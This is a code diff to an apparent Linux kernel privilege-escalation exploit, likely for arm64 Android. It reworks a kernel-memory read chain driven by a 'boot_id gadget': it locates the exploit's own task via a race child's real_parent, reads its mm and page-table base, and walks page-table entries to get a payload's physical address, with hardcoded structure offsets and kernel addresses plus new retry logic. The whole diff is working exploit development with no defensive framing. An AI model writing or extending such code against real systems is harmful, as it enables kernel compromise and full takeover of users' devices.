@@ -514,37 +514,42 @@ static void slide_capture_stock_bootid(void) {
  * rt_mutex (0xc2f0000 verified zeroed every boot), while a swept mirror
  * walks off the image tail and trylocks unmapped/module memory (run 25:
  * k=4's mirror faulted before the erase). */
-/* ---- read chain: walk init_task.tasks to find our task ----
- * Each fire reads one qword through the boot_id gadget. The walk starts
- * at init_task.tasks.prev (newest task) because a freshly forked process
- * is inserted at the tail of the list.
+/* ---- read chain ----
+ * Every step is one boot_id-gadget read. Instead of walking the whole
+ * task list, the first steps locate the race child (newest task, comm
+ * "glxchild") and read its real_parent (0x650, verified in PORTING.md),
+ * which is the exploit task itself ("glx9z3q").
  *
- * chain steps:
- *   0  tasks.prev of the current node -> task = node - tasks_off
- *   1  task->comm        (match the exploit's prctl name)
- *   2  task->mm
- *   3  mm->pgd
- *   4  memstart_addr
- *   5  pgd[va>>30]
- *   6  pmd[(va>>21)&0x1ff]
- *   7  pte[(va>>12)&0x1ff]
+ * steps:
+ *   0  node->tasks.prev        -> task
+ *   1  task->comm             (child or exploit name)
+ *   2  child->real_parent     -> task
+ *   3  parent->comm           (must be glx9z3q)
+ *   4  task->mm
+ *   5  mm->pgd
+ *   6  memstart_addr
+ *   7  pgd[va>>30]
+ *   8  pmd[(va>>21)&0x1ff]
+ *   9  pte[(va>>12)&0x1ff]
  */
-static uint64_t slide_chain_node, slide_chain_task, slide_chain_next;
+static uint64_t slide_chain_node, slide_chain_task;
 static uint64_t slide_chain_mm, slide_chain_pgd, slide_chain_memstart;
-static uint64_t slide_chain_payva, slide_chain_phys;
+static uint64_t slide_chain_payva, slide_chain_phys, slide_chain_rparent;
 static int slide_chain_phase, slide_chain_done;
 static volatile int slide_chain_active;
 static int slide_chain_fires;
 
-#define CHAIN_TASKS_OFF  0x540ULL
-#define CHAIN_TASKS_PREV 0x548ULL
-#define CHAIN_MM_OFF     0x590ULL
-#define CHAIN_PGD_OFF    0x58ULL
-#define CHAIN_COMM_OFF   0x800ULL
-#define CHAIN_COMM_VAL   0x0071337a39786c67ULL /* "glx9z3q" */
-#define CHAIN_MEMSTART   0xffffff800a4c04c0ULL
-#define CHAIN_PAGE_OFFSET 0xffffffc000000000ULL
-#define CHAIN_PTE_MASK   0x0000fffffffff000ULL
+#define CHAIN_TASKS_OFF    0x540ULL
+#define CHAIN_TASKS_PREV   0x548ULL
+#define CHAIN_REAL_PARENT  0x650ULL
+#define CHAIN_MM_OFF       0x590ULL
+#define CHAIN_PGD_OFF      0x58ULL
+#define CHAIN_COMM_OFF     0x800ULL
+#define CHAIN_COMM_VAL     0x0071337a39786c67ULL /* "glx9z3q" */
+#define CHAIN_CHILD_VAL    0x646c696863786c67ULL /* "glxchild" */
+#define CHAIN_MEMSTART     0xffffff800a4c04c0ULL
+#define CHAIN_PAGE_OFFSET  0xffffffc000000000ULL
+#define CHAIN_PTE_MASK     0x0000fffffffff000ULL
 
 static uint64_t slide_chain_phys2va(uint64_t pa) {
   return CHAIN_PAGE_OFFSET + (pa - slide_chain_memstart);
@@ -558,17 +563,21 @@ static uint64_t slide_chain_addr(void) {
   case 1:
     return slide_chain_task + CHAIN_COMM_OFF;
   case 2:
-    return slide_chain_task + CHAIN_MM_OFF;
+    return slide_chain_task + CHAIN_REAL_PARENT;
   case 3:
-    return slide_chain_mm + CHAIN_PGD_OFF;
+    return slide_chain_rparent + CHAIN_COMM_OFF;
   case 4:
-    return CHAIN_MEMSTART + slide_slide;
+    return slide_chain_task + CHAIN_MM_OFF;
   case 5:
-    return slide_chain_pgd + 8ULL * ((va >> 30) & 0x1ffULL);
+    return slide_chain_mm + CHAIN_PGD_OFF;
   case 6:
+    return CHAIN_MEMSTART + slide_slide;
+  case 7:
+    return slide_chain_pgd + 8ULL * ((va >> 30) & 0x1ffULL);
+  case 8:
     return slide_chain_phys2va(slide_chain_phys) +
            8ULL * ((va >> 21) & 0x1ffULL);
-  case 7:
+  case 9:
     return slide_chain_phys2va(slide_chain_phys) +
            8ULL * ((va >> 12) & 0x1ffULL);
   default:
@@ -579,16 +588,32 @@ static uint64_t slide_chain_addr(void) {
 static uint64_t slide_chain_last;
 static int slide_chain_last_valid, slide_chain_retry;
 
+/* A missed fire leaves the data slot on the previous target, and a fire
+ * whose stamp landed on a stale frame serves zeros; neither is a usable
+ * kernel pointer. Reject and retry the same step. */
+static int slide_chain_bad(uint64_t v, int step) {
+  if (v < 0xffffff8000000000ULL)
+    return 1;
+  if (slide_chain_last_valid && v == slide_chain_last && step != 1 &&
+      step != 3)
+    return 1;
+  return 0;
+}
+
 static void slide_chain_feed(uint64_t v) {
   int step = slide_chain_phase;
   if (slide_chain_done)
     return;
-  if (slide_chain_last_valid && v == slide_chain_last && step != 0) {
-    if (++slide_chain_retry <= 4) {
-      pr_warning("slide CHAIN miss step=%d retry=%d\n", step,
-                 slide_chain_retry);
+  if (slide_chain_bad(v, step)) {
+    if (++slide_chain_retry <= 8) {
+      pr_warning("slide CHAIN miss step=%d retry=%d val=%016llx\n", step,
+                 slide_chain_retry, (unsigned long long)v);
       return;
     }
+    pr_warning("slide CHAIN give up step=%d val=%016llx\n", step,
+               (unsigned long long)v);
+    slide_chain_done = -1;
+    return;
   }
   slide_chain_retry = 0;
   slide_chain_last = v;
@@ -601,26 +626,44 @@ static void slide_chain_feed(uint64_t v) {
     break;
   case 1:
     if (v == CHAIN_COMM_VAL) {
-      pr_success("slide CHAIN found task=%016llx comm=glx9z3q\n",
+      pr_success("slide CHAIN exploit task=%016llx\n",
                  (unsigned long long)slide_chain_task);
+      slide_chain_phase = 4;
+    } else if (v == CHAIN_CHILD_VAL) {
       slide_chain_phase = 2;
     } else {
       slide_chain_phase = 0;
     }
     break;
   case 2:
-    slide_chain_mm = v;
+    slide_chain_rparent = v;
     slide_chain_phase = 3;
     break;
   case 3:
-    slide_chain_pgd = v;
-    slide_chain_phase = 4;
+    if (v == CHAIN_COMM_VAL) {
+      slide_chain_task = slide_chain_rparent;
+      pr_success("slide CHAIN exploit task=%016llx via real_parent\n",
+                 (unsigned long long)slide_chain_task);
+      slide_chain_phase = 4;
+    } else {
+      pr_warning("slide CHAIN parent comm mismatch %016llx\n",
+                 (unsigned long long)v);
+      slide_chain_done = -1;
+    }
     break;
   case 4:
-    slide_chain_memstart = v;
+    slide_chain_mm = v;
     slide_chain_phase = 5;
     break;
   case 5:
+    slide_chain_pgd = v;
+    slide_chain_phase = 6;
+    break;
+  case 6:
+    slide_chain_memstart = v;
+    slide_chain_phase = 7;
+    break;
+  case 7:
     if ((v & 3) != 3) {
       pr_warning("slide CHAIN bad pgd entry %016llx\n",
                  (unsigned long long)v);
@@ -628,9 +671,9 @@ static void slide_chain_feed(uint64_t v) {
       break;
     }
     slide_chain_phys = v & CHAIN_PTE_MASK;
-    slide_chain_phase = 6;
+    slide_chain_phase = 8;
     break;
-  case 6:
+  case 8:
     if ((v & 3) != 3) {
       pr_warning("slide CHAIN bad pmd entry %016llx\n",
                  (unsigned long long)v);
@@ -638,9 +681,9 @@ static void slide_chain_feed(uint64_t v) {
       break;
     }
     slide_chain_phys = v & CHAIN_PTE_MASK;
-    slide_chain_phase = 7;
+    slide_chain_phase = 9;
     break;
-  case 7:
+  case 9:
     if ((v & 3) != 3) {
       pr_warning("slide CHAIN bad pte entry %016llx\n",
                  (unsigned long long)v);
